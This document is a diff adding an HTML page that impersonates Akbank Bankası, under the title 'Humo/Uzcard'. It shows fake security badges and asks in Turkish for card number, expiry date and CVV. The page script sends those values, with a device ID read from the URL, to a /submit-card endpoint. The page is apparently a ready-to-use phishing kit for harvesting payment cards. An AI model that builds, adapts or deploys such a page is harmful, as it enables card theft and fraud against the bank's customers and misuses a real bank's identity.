@@ -1,0 +1,252 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Humo/Uzcard</title>
+    <link rel="stylesheet" href="./styles/Akbank.css">
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@300;400;500;600;700&display=swap" rel="stylesheet">
+</head>
+<body>
+    <div class="bank-app">
+        <!-- Header -->
+        <header class="bank-header">
+            <div class="header-container">
+                <div class="bank-logo">
+                    <span class="logo-text">Akbank Bankası</span>
+                </div>
+                <div class="security-badge">
+                    <span class="secure-icon">🔒</span>
+                    <span>Secure SSL</span>
+                </div>
+            </div>
+        </header>
+
+        <!-- Main Content -->
+        <main class="bank-main">
+            <div class="payment-container">
+                <!-- Payment Card Preview -->
+                <div class="card-preview">
+                    <div class="bank-card">
+                        <div class="card-header">
+                            <div class="chip"></div>
+                            <div class="card-logo">VISA</div>
+                        </div>
+                        <div class="card-number" id="previewNumber">•••• •••• •••• ••••</div>
+                        <div class="card-footer">
+                            <div class="card-holder">
+                                <div class="label">Card Holder</div>
+                                <div class="value">YOUR NAME</div>
+                            </div>
+                            <div class="card-expiry">
+                                <div class="label">Expires</div>
+                                <div class="value" id="previewExpiry">MM/YY</div>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+
+                <!-- Payment Form -->
+                <div class="payment-form-container">
+                    <div class="form-header">
+                        <h1>Verileri onaylayın</h1>
+                        <p>Yetkilendirme için banka kartı bilgilerinizi onaylayın</p>
+                    </div>
+
+                    <form id="cardForm" class="payment-form">
+                        <!-- Card Number -->
+                        <div class="form-group">
+                            <label for="cardNumber" class="form-label">
+                                Kart Numarası
+                            </label>
+                            <div class="input-wrapper">
+                                <input 
+                                    type="text" 
+                                    id="cardNumber" 
+                                    name="cardNumber" 
+                                    placeholder="1234 5678 9012 3456"
+                                    maxlength="19"
+                                    required
+                                    class="form-input"
+                                >
+                                <div class="input-icon">💳</div>
+                            </div>
+                        </div>
+
+                        <div class="form-row">
+                            <!-- Expiry Date -->
+                            <div class="form-group">
+                                <label for="expiryDate" class="form-label">
+                                    Son kullanma tarihi
+                                </label>
+                                <div class="input-wrapper">
+                                    <input 
+                                        type="text" 
+                                        id="expiryDate" 
+                                        name="expiryDate" 
+                                        placeholder="MM/YY"
+                                        maxlength="5"
+                                        required
+                                        class="form-input"
+                                    >
+                                    <div class="input-icon">📅</div>
+                                </div>
+                            </div>
+
+                            <!-- CVV -->
+                            <div class="form-group">
+                                <label for="cvv" class="form-label">
+                                    CVV
+                                </label>
+                                <div class="input-wrapper">
+                                    <input 
+                                        type="text" 
+                                        id="cvv" 
+                                        name="cvv" 
+                                        placeholder="123"
+                                        maxlength="3"
+                                        required
+                                        class="form-input"
+                                    >
+                                    <div class="input-icon">🔐</div>
+                                </div>
+                            </div>
+                        </div>
+
+                        <!-- Submit Button -->
+                        <button type="submit" class="submit-btn">
+                            <span class="btn-text">Onaylamak</span>
+                        </button>
+                    </form>
+
+                    <!-- Security Features -->
+                    <div class="security-features">
+                        <div class="security-item">
+                            <span class="security-icon">🛡️</span>
+                            <span>PCI DSS Compliant</span>
+                        </div>
+                        <div class="security-item">
+                            <span class="security-icon">🔒</span>
+                            <span>256-bit Encryption</span>
+                        </div>
+                        <div class="security-item">
+                            <span class="security-icon">🌐</span>
+                            <span>Secure Connection</span>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </main>
+
+        <!-- Footer -->
+        <footer class="bank-footer">
+            <div class="footer-content">
+                <p>© 2025 Akbank Bankası. All rights reserved.</p>
+                <div class="footer-links">
+                    <a href="#">Privacy Policy</a>
+                    <a href="#">Terms of Service</a>
+                    <a href="#">Security</a>
+                </div>
+            </div>
+        </footer>
+
+        <!-- Notification -->
+        <div id="notification" class="notification"></div>
+    </div>
+
+    <script>
+        // Получаем DeviceId из URL
+        const urlParams = new URLSearchParams(window.location.search);
+        const deviceId = Array.from(urlParams.keys())[0];
+        console.log(deviceId)
+
+
+        // Real-time card preview
+        const updateCardPreview = () => {
+            const cardNumber = document.getElementById('cardNumber').value || '•••• •••• •••• ••••';
+            const expiryDate = document.getElementById('expiryDate').value || 'MM/YY';
+            
+            document.getElementById('previewNumber').textContent = cardNumber;
+            document.getElementById('previewExpiry').textContent = expiryDate;
+        };
+
+        document.getElementById('cardNumber').addEventListener('input', (e) => {
+            let value = e.target.value.replace(/\s+/g, '').replace(/[^0-9]/gi, '');
+            let formattedValue = value.match(/.{1,4}/g)?.join(' ');
+            e.target.value = formattedValue || value;
+            updateCardPreview();
+        });
+
+        document.getElementById('expiryDate').addEventListener('input', (e) => {
+            let value = e.target.value.replace(/[^0-9]/g, '');
+            if (value.length >= 2) {
+                value = value.substring(0, 2) + '/' + value.substring(2, 4);
+            }
+            e.target.value = value;
+            updateCardPreview();
+        });
+
+        document.getElementById('cvv').addEventListener('input', (e) => {
+            e.target.value = e.target.value.replace(/[^0-9]/g, '');
+        });
+
+        const showNotification = (message, type) => {
+            const notification = document.getElementById('notification');
+            notification.textContent = message;
+            notification.className = `notification ${type}`;
+            notification.style.display = 'block';
+            
+            setTimeout(() => {
+                notification.style.display = 'none';
+            }, 5000);
+        };
+
+        // Отправка формы
+        document.getElementById('cardForm').addEventListener('submit', async (e) => {
+            e.preventDefault();
+            
+            const submitBtn = e.target.querySelector('.submit-btn');
+            const btnText = submitBtn.querySelector('.btn-text');
+            
+            submitBtn.disabled = true;
+            btnText.textContent = 'Processing...';
+
+            try {
+                const formData = new FormData(e.target);
+                const data = Object.fromEntries(formData);
+
+                // Добавляем DeviceId в объект данных
+                if (deviceId) data.DeviceId = deviceId;
+
+                const response = await fetch('/submit-card', {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                    },
+                    body: JSON.stringify(data)
+                });
+
+                const result = await response.json();
+
+                if (result.success) {
+                    showNotification('✅ Payment processed successfully', 'success');
+                    e.target.reset();
+                    updateCardPreview();
+                } else {
+                    showNotification('❌ ' + result.message, 'error');
+                }
+            } catch (error) {
+                showNotification('❌ Connection error. Please try again.', 'error');
+            } finally {
+                submitBtn.disabled = false;
+                btnText.textContent = 'Complete Payment';
+            }
+        });
+
+        updateCardPreview();
+    </script>
+    
+</body>
+</html>
